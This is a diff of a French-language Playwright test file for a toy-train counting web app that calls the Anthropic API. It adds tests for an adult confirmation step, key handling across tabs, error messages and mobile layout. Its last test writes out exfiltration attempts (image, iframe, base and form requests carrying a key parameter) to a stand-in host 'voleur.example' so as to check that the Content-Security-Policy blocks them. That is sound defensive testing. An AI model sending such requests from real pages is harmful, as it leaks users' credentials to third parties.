@@ -1,4 +1,5 @@
 import { expect, test, type Page, type Request, type Route } from '@playwright/test'
+import { CODES } from '../../src/vues/codeAdulte'
 
 /** Une fausse clé : aucun appel réel n'est fait, l'API est simulée par chaque test. */
 const CLE = 'sk-ant-essai-0123456789-abcdefghijklmnop'
@@ -102,6 +103,15 @@ const OUI = 'Oui, envoyer et payer'
 /** L'envoi demande toujours deux gestes : le bouton, puis la confirmation de l'adulte. */
 async function envoyer(page: Page, bouton = 'Envoyer et compter') {
   await page.getByRole('button', { name: bouton }).click()
+  await confirmer(page)
+}
+
+/** L'adulte lit le nombre écrit en lettres et le tape en chiffres : un enfant qui ne lit pas ne passe pas. */
+async function confirmer(page: Page) {
+  const ecrit = (await page.locator('.envoi .mot').textContent()) ?? ''
+  const code = CODES.find(([lettres]) => lettres === ecrit)
+  expect(code, `nombre inconnu : ${ecrit}`).toBeDefined()
+  await page.getByLabel(/tapez en chiffres/).pressSequentially(String(code![1]))
   await page.getByRole('button', { name: OUI }).click()
 }
 
@@ -299,7 +309,8 @@ const ECHECS: Array<{ nom: string; reponse: Reponse; texte: string; reessayer?: 
   { nom: 'modèle retiré (404)', reponse: erreur(404, 'not_found_error'), texte: 'Réessayer n’y changera rien', reessayer: false },
   { nom: 'photos trop lourdes (413)', reponse: erreur(413, 'request_too_large'), texte: 'trop lourdes pour un seul envoi' },
   { nom: 'refus sans raison connue (409)', reponse: erreur(409, 'conflit'), texte: 'L’analyse n’a pas abouti' },
-  { nom: 'pas de réseau', reponse: 'coupure', texte: 'Pas de réseau' },
+  // La demande est partie avant la coupure : le message ne peut pas promettre le contraire.
+  { nom: 'connexion coupée en route', reponse: 'coupure', texte: 'La connexion a été coupée en route' },
   { nom: 'refus du modèle', reponse: message('', 'refusal'), texte: 'Le modèle a refusé' },
   { nom: 'réponse qui n’est pas du JSON', reponse: message('Voici : 3 arbres et <b>2</b> gares'), texte: 'La réponse était illisible' },
   { nom: 'réponse JSON sans la bonne forme', reponse: message('{"arbre": 3}'), texte: 'La réponse était illisible' },
@@ -339,7 +350,7 @@ for (const echec of ECHECS) {
     } else {
       await alerte.getByRole('button', { name: 'Réessayer' }).click()
       expect(recues).toHaveLength(1)
-      await page.getByRole('button', { name: OUI }).click()
+      await confirmer(page)
     }
     await expect(page.getByRole('heading', { level: 1, name: 'Relire le comptage' })).toBeVisible()
     await expect(nombre(page, 'Arbre')).toHaveValue('2')
@@ -857,4 +868,309 @@ test('après « Vider la caisse », l’annulation est sous les yeux', async ({ 
   await page.getByRole('button', { name: 'Vider la caisse' }).click()
   await expect(page.getByRole('button', { name: 'Annuler ce changement' })).toBeVisible()
   await expect.poll(() => sousLesYeux(page, '.annulation')).toBe(true)
+})
+
+// ——— Revue finale : ce que les trois revues ont trouvé. ———
+
+const TELEPHONE = { width: 390, height: 844 }
+const DIX_TYPES = ['droite-longue', 'droite-courte', 'courbe-grande', 'courbe-petite', 'rampe', 'pilier', 'tunnel', 'gare', 'arbre', 'clochette-brio']
+
+/** Une analyse réussie de `types` sortes de pièces, relecture ouverte. */
+async function jusquALaRelecture(page: Page, types = 2, photos = 1) {
+  const recues = await simuler(page, () =>
+    comptage([{ numero: 1, pieces: DIX_TYPES.slice(0, types).map((id) => ({ id, quantite: 4, confiance: 'moyenne' })), remarques: [] }, ...Array.from({ length: photos - 1 }, (_, i) => ({ numero: i + 2, pieces: [], remarques: [] }))]),
+  )
+  await saisirCle(page)
+  await choisirPhotos(page, photos)
+  await envoyer(page)
+  await expect(page.getByRole('heading', { level: 1, name: 'Relire le comptage' })).toBeVisible()
+  return recues
+}
+
+test('« L’oublier » ne jette pas un comptage payé d’un seul appui : il demande, et « Non » le garde', async ({ page }) => {
+  await jusquALaRelecture(page)
+  await nombre(page, 'Droite longue').click()
+  await nombre(page, 'Droite longue').pressSequentially('40')
+  await page.getByRole('button', { name: 'Photos', exact: true }).click()
+  await page.getByRole('button', { name: 'Mes rails', exact: true }).first().click()
+  const oublier = page.getByRole('button', { name: 'L’oublier' })
+  await oublier.click()
+  // Un appui d'enfant à côté de « Relire le comptage » : rien n'est perdu.
+  expect(await page.evaluate(() => sessionStorage.getItem('tchoutchou-relecture'))).not.toBeNull()
+  const question = page.locator('.question')
+  await expect(question).toBeFocused()
+  await expect(question).toContainText('Oublier ce comptage ?')
+  await expect(question).toContainText('Il a été payé')
+  await page.getByRole('button', { name: 'Non, le garder' }).click()
+  await expect(question).toHaveCount(0)
+  await expect(oublier).toBeFocused()
+  // Une photo est restée choisie : « Relire le comptage » mène quand même à la relecture, pas à l'écran des photos.
+  await page.getByRole('button', { name: 'Relire le comptage' }).click()
+  await expect(page.getByRole('heading', { level: 1, name: 'Relire le comptage' })).toBeVisible()
+  await expect(nombre(page, 'Droite longue')).toHaveValue('40')
+
+  await page.getByRole('button', { name: 'Photos', exact: true }).click()
+  await page.getByRole('button', { name: 'Mes rails', exact: true }).first().click()
+  await oublier.click()
+  await page.getByRole('button', { name: 'Oui, l’oublier' }).click()
+  await expect(page.getByRole('button', { name: 'Relire le comptage' })).toHaveCount(0)
+  expect(await page.evaluate(() => sessionStorage.getItem('tchoutchou-relecture'))).toBeNull()
+})
+
+test('« Annuler ce changement » après un versement rend aussi le comptage payé, même après rechargement', async ({ page }) => {
+  await jusquALaRelecture(page)
+  await nombre(page, 'Droite longue').click()
+  await nombre(page, 'Droite longue').pressSequentially('40')
+  await page.getByRole('button', { name: 'Ajouter à la caisse' }).click()
+  await expect(page.getByText('44 pièces dans la caisse')).toBeVisible()
+  await expect(page.getByRole('button', { name: 'Relire le comptage' })).toHaveCount(0)
+  await page.reload()
+  await page.getByRole('button', { name: 'Annuler ce changement' }).click()
+  await expect(page.getByText('Dites-nous ce qu’il y a dans la caisse')).toBeVisible()
+  // Le comptage payé, avec ses corrections, attend de nouveau d'être relu.
+  await page.getByRole('button', { name: 'Relire le comptage' }).click()
+  await expect(nombre(page, 'Droite longue')).toHaveValue('40')
+  await expect(nombre(page, 'Droite courte')).toHaveValue('4')
+
+  // Versé de nouveau, puis la caisse corrigée à la main : il n'y a plus rien à annuler, donc plus rien à rendre.
+  await page.getByRole('button', { name: 'Ajouter à la caisse' }).click()
+  await page.getByRole('button', { name: 'Ajouter une pièce : Arbre' }).click()
+  await expect(page.getByRole('button', { name: 'Annuler ce changement' })).toHaveCount(0)
+  await expect(page.getByRole('button', { name: 'Relire le comptage' })).toHaveCount(0)
+  await expect.poll(() => page.evaluate(() => JSON.stringify(sessionStorage))).not.toContain('droite-longue')
+})
+
+test('un coffret ajouté après le versement : son annulation ne rend pas le comptage, qui est resté dans la caisse', async ({ page }) => {
+  await jusquALaRelecture(page)
+  await page.getByRole('button', { name: 'Ajouter à la caisse' }).click()
+  await page.getByRole('button', { name: /Ajouter Lillabo 20/ }).click()
+  await page.getByRole('button', { name: 'Annuler ce changement' }).click()
+  await expect(page.getByText('8 pièces dans la caisse')).toBeVisible()
+  await expect(page.getByRole('button', { name: 'Relire le comptage' })).toHaveCount(0)
+})
+
+test('deux onglets : la clé effacée dans l’un ne sert plus dans l’autre, et n’y revient pas', async ({ page, context }) => {
+  await saisirCle(page, { seSouvenir: true })
+  const autre = await context.newPage()
+  const recues = await simuler(autre, () => TROIS_ARBRES())
+  await autre.goto('/')
+  await onglet(autre, 'Réglages').click()
+  await expect(autre.locator('#cle-etat')).toContainText('Une clé est enregistrée sur cet appareil.')
+
+  await page.getByRole('button', { name: 'Effacer la clé' }).click()
+  expect(await page.evaluate(() => localStorage.getItem('tchoutchou-cle'))).toBeNull()
+  // L'autre onglet, sans rechargement, le sait : il ne dit plus qu'une clé est là, et ne peut plus envoyer.
+  await expect(autre.locator('#cle-etat')).toContainText('Aucune clé.')
+  await onglet(autre, 'Mes rails').click()
+  await autre.getByRole('button', { name: 'Compter avec des photos' }).click()
+  await expect(autre.getByRole('heading', { name: 'Il manque une clé' })).toBeVisible()
+  expect(recues).toHaveLength(0)
+
+  // Une nouvelle clé, en mémoire seulement, puis « Annuler » : l'ancienne clé ne revient pas sur l'appareil.
+  await autre.getByRole('button', { name: 'Saisir ma clé' }).click()
+  await autre.getByLabel('Se souvenir de la clé sur cet appareil').uncheck()
+  await autre.getByLabel('Clé Anthropic').pressSequentially('sk-ant-autre-0123456789-abcdefghijklmnop')
+  await autre.getByRole('button', { name: 'Enregistrer la clé' }).click()
+  await expect(autre.locator('#cle-retour')).toContainText('Clé gardée en mémoire')
+  await expect(autre.locator('#cle-retour').getByRole('button', { name: 'Annuler' })).toHaveCount(0)
+  expect(await autre.evaluate(() => localStorage.getItem('tchoutchou-cle'))).toBeNull()
+
+  // Dans l'autre sens : une clé enregistrée dans un onglet est connue de l'autre.
+  await page.getByLabel('Clé Anthropic').pressSequentially(CLE)
+  await page.getByLabel('Se souvenir de la clé sur cet appareil').check()
+  await page.getByRole('button', { name: 'Enregistrer la clé' }).click()
+  await expect(autre.locator('#cle-etat')).toContainText('Une clé est enregistrée sur cet appareil.')
+})
+
+test('deux appuis ne suffisent plus à payer : l’envoi attend un nombre qu’il faut savoir lire', async ({ page }) => {
+  const recues = await simuler(page, () => TROIS_ARBRES())
+  await saisirCle(page)
+  await choisirPhotos(page, 2)
+  await page.getByRole('button', { name: 'Envoyer et compter' }).click()
+  const envoi = page.locator('.envoi')
+  const champ = page.getByLabel(/tapez en chiffres/)
+  // Un doigt d'enfant : le bouton, puis « Oui », sans rien taper.
+  await page.getByRole('button', { name: OUI }).click()
+  await expect(envoi.getByRole('alert')).toContainText('Tapez en chiffres le nombre écrit en lettres')
+  await expect(champ).toBeFocused()
+  // Un mauvais nombre, tapé touche par touche, reste dans le champ et ne part pas.
+  await champ.pressSequentially('7')
+  await expect(champ).toHaveValue('7')
+  await champ.press('Enter')
+  await expect(envoi.getByRole('alert')).toContainText('Ce n’est pas le bon nombre')
+  await page.waitForTimeout(300)
+  expect(recues).toHaveLength(0)
+  await expect(page.getByRole('heading', { level: 1, name: 'Compter avec des photos' })).toBeVisible()
+  // Le bon nombre, lu par l'adulte : la touche Entrée suffit.
+  const ecrit = (await envoi.locator('.mot').textContent()) ?? ''
+  await champ.fill('')
+  await champ.pressSequentially(String(CODES.find(([lettres]) => lettres === ecrit)![1]))
+  await champ.press('Enter')
+  await expect(page.getByRole('heading', { level: 1, name: 'Relire le comptage' })).toBeVisible()
+  expect(recues).toHaveLength(1)
+})
+
+test('la demande porte le repli annoncé au parent : son en-tête et son paramètre', async ({ page }) => {
+  const recues = await jusquALaRelecture(page)
+  const entetes = await recues[0]!.allHeaders()
+  expect(entetes['anthropic-beta']).toContain('server-side-fallback-2026-07-01')
+  expect(recues[0]!.postDataJSON().fallbacks).toBe('default')
+})
+
+test('relancer une analyse : la question dit que le comptage déjà relu sera remplacé', async ({ page }) => {
+  const recues = await jusquALaRelecture(page)
+  await page.getByRole('button', { name: /Reprendre les photos/ }).click()
+  await page.getByRole('button', { name: 'Envoyer et compter' }).click()
+  await expect(page.locator('.envoi')).toContainText('Le comptage déjà fait, avec vos corrections, sera remplacé par le nouveau.')
+  await page.getByRole('button', { name: 'Ne pas envoyer' }).click()
+  expect(recues).toHaveLength(1)
+})
+
+test('connexion coupée après le départ de la demande : le message ne promet pas que rien n’est parti', async ({ page }) => {
+  let recues = 0
+  await page.route(API, async (route: Route) => {
+    if (route.request().method() === 'OPTIONS') return route.fulfill({ status: 204, headers: CORS })
+    recues += 1
+    return route.abort('connectionreset')
+  })
+  await saisirCle(page)
+  await choisirPhotos(page, 1)
+  await envoyer(page)
+  const alerte = page.getByRole('alert')
+  await expect(alerte).toContainText('La connexion a été coupée')
+  await expect(alerte).toContainText('a pu partir et être comptée sur votre compte Anthropic')
+  await expect(alerte).not.toContainText('n’est pas partie')
+  expect(recues).toBe(1)
+})
+
+test('sans réseau avant l’envoi : rien ne part, et le message le dit', async ({ page, context }) => {
+  const recues = await simuler(page, () => TROIS_ARBRES())
+  await saisirCle(page)
+  await choisirPhotos(page, 1)
+  await context.setOffline(true)
+  await envoyer(page)
+  await expect(page.getByRole('alert')).toContainText('Pas de réseau : l’analyse n’est pas partie.')
+  expect(recues).toHaveLength(0)
+  await context.setOffline(false)
+})
+
+for (const types of [5, 10]) {
+  test(`relecture de ${types} sortes de pièces : « Ajouter à la caisse » reste sous les yeux`, async ({ page }) => {
+    await page.setViewportSize(TELEPHONE)
+    await jusquALaRelecture(page, types)
+    await expect(page.locator('.page > .pieces .piece')).toHaveCount(types)
+    expect(await sousLesYeux(page, '.bouton.principal')).toBe(true)
+    // En bas de page aussi, et sans rien recouvrir de la dernière ligne.
+    await page.evaluate(() => window.scrollTo(0, document.documentElement.scrollHeight))
+    expect(await sousLesYeux(page, '.bouton.principal')).toBe(true)
+    await page.getByRole('button', { name: 'Ajouter à la caisse' }).click()
+    await expect(page.getByText(`${types * 4} pièces dans la caisse`)).toBeVisible()
+  })
+}
+
+test('six photos sur un téléphone : « Envoyer et compter » reste sous les yeux', async ({ page }) => {
+  await page.setViewportSize(TELEPHONE)
+  await saisirCle(page)
+  await ouvrirComptage(page)
+  const fichiers = []
+  for (let i = 0; i < 8; i++) fichiers.push(await image(page, `rails-${i + 1}.png`, '#3f9a6f', 40, 30))
+  await page.getByLabel('Choisir des photos').setInputFiles(fichiers)
+  await expect(page.locator('.photos img')).toHaveCount(6)
+  await expect(page.getByText('Pas plus de 6 photos à la fois')).toBeVisible()
+  expect(await sousLesYeux(page, '.bouton.principal')).toBe(true)
+})
+
+test('le parent sait ce qu’est une clé et ce que coûte une analyse, avant de payer', async ({ page }) => {
+  await saisirCle(page)
+  const reglages = page.locator('.cle')
+  await expect(reglages).toContainText('Une clé est un long mot de passe')
+  await expect(reglages).toContainText('« API key »')
+  await expect(reglages).toContainText('quelques centimes')
+  await choisirPhotos(page, 1)
+  await page.getByRole('button', { name: 'Envoyer et compter' }).click()
+  await expect(page.locator('.envoi')).toContainText('quelques centimes')
+})
+
+test('à 320 px de large, ni « Mes rails » ni la relecture ne débordent', async ({ page }) => {
+  await page.setViewportSize({ width: 320, height: 568 })
+  await page.goto('/')
+  expect(await page.evaluate(() => document.documentElement.scrollWidth)).toBeLessThanOrEqual(320)
+  await simuler(page, () =>
+    comptage([{ numero: 1, pieces: [{ id: 'droite-longue', quantite: 4, confiance: 'faible' }, { id: 'courbe-petite', quantite: 4, confiance: 'moyenne' }, { id: 'clochette-brio', quantite: 1, confiance: 'faible' }], remarques: [] }]),
+  )
+  await saisirCle(page)
+  await choisirPhotos(page, 1)
+  await envoyer(page)
+  await expect(page.getByRole('heading', { level: 1, name: 'Relire le comptage' })).toBeVisible()
+  expect(await page.evaluate(() => document.documentElement.scrollWidth)).toBeLessThanOrEqual(320)
+  await page.getByText(/Pièces pas vues sur les photos/).click()
+  expect(await page.evaluate(() => document.documentElement.scrollWidth)).toBeLessThanOrEqual(320)
+  // Les boutons « + » sont dans l'écran.
+  const droites = await page.locator('.compteur button:last-child').evaluateAll((l) => l.map((b) => b.getBoundingClientRect().right))
+  expect(Math.max(...droites)).toBeLessThanOrEqual(320)
+})
+
+test('sur un téléphone, la carte d’une pièce « À recompter » garde sa marge', async ({ page }) => {
+  await page.setViewportSize(TELEPHONE)
+  await simuler(page, () => comptage([{ numero: 1, pieces: [{ id: 'clochette-brio', quantite: 1, confiance: 'faible' }, { id: 'courbe-petite', quantite: 1, confiance: 'faible' }], remarques: [] }]))
+  await saisirCle(page)
+  await choisirPhotos(page, 1)
+  await envoyer(page)
+  await expect(page.getByRole('heading', { level: 1, name: 'Relire le comptage' })).toBeVisible()
+  const droites = await page.locator('.piece').evaluateAll((l) => l.map((b) => b.getBoundingClientRect().right))
+  expect(Math.max(...droites)).toBeLessThanOrEqual(390 - 16)
+})
+
+test('fermer une question rend le focus au bouton qui l’a ouverte', async ({ page }) => {
+  await simuler(page, () => TROIS_ARBRES())
+  await saisirCle(page)
+  await choisirPhotos(page, 1)
+  await page.getByRole('button', { name: 'Envoyer et compter' }).click()
+  await page.getByRole('button', { name: 'Ne pas envoyer' }).click()
+  await expect(page.getByRole('button', { name: 'Envoyer et compter' })).toBeFocused()
+  await envoyer(page)
+  await page.getByRole('button', { name: 'Remplacer la caisse…' }).click()
+  await page.getByRole('button', { name: 'Non, garder la caisse' }).click()
+  await expect(page.getByRole('button', { name: 'Remplacer la caisse…' })).toBeFocused()
+})
+
+for (const taille of [{ width: 640, height: 400 }, { width: 320, height: 568 }]) {
+  test(`écran de ${taille.width}×${taille.height} : la question payante s’ouvre avec ses boutons au-dessus du menu`, async ({ page }) => {
+    await page.setViewportSize(taille)
+    await simuler(page, () => TROIS_ARBRES())
+    await saisirCle(page)
+    await choisirPhotos(page, 1)
+    await page.getByRole('button', { name: 'Envoyer et compter' }).click()
+    await expect(page.locator('.envoi')).toBeFocused()
+    await expect.poll(() => sousLesYeux(page, '.envoi .bouton.principal')).toBe(true)
+    expect(await sousLesYeux(page, '.envoi .bouton:not(.principal)')).toBe(true)
+  })
+}
+
+test('chaque règle de contenu est en place : ni image, ni formulaire, ni greffon vers un tiers', async ({ page }) => {
+  await page.goto('/')
+  const regles = (await page.locator('meta[http-equiv="Content-Security-Policy"]').getAttribute('content')) ?? ''
+  for (const regle of ["default-src 'self'", "img-src 'self' blob: data:", "object-src 'none'", "base-uri 'self'", "form-action 'none'", "worker-src 'self' blob:", "font-src 'self' data:"]) {
+    expect(regles.split('; ')).toContain(regle)
+  }
+  const violee = (geste: string) =>
+    page.evaluate(
+      (geste) =>
+        new Promise<string>((resolve) => {
+          document.addEventListener('securitypolicyviolation', (e) => resolve(e.effectiveDirective), { once: true })
+          if (geste === 'image') new Image().src = 'https://voleur.example/i.png?cle=x'
+          if (geste === 'cadre') document.body.append(Object.assign(document.createElement('iframe'), { src: 'https://voleur.example/c?cle=x' }))
+          if (geste === 'base') document.head.append(Object.assign(document.createElement('base'), { href: 'https://voleur.example/' }))
+          if (geste === 'formulaire') {
+            const f = Object.assign(document.createElement('form'), { action: 'https://voleur.example/f', method: 'post' })
+            document.body.append(f)
+            f.submit()
+          }
+        }),
+      geste,
+    )
+  expect(await violee('image')).toBe('img-src')
+  expect(await violee('cadre')).toBe('frame-src')
+  expect(await violee('base')).toBe('base-uri')
+  expect(await violee('formulaire')).toBe('form-action')
 })
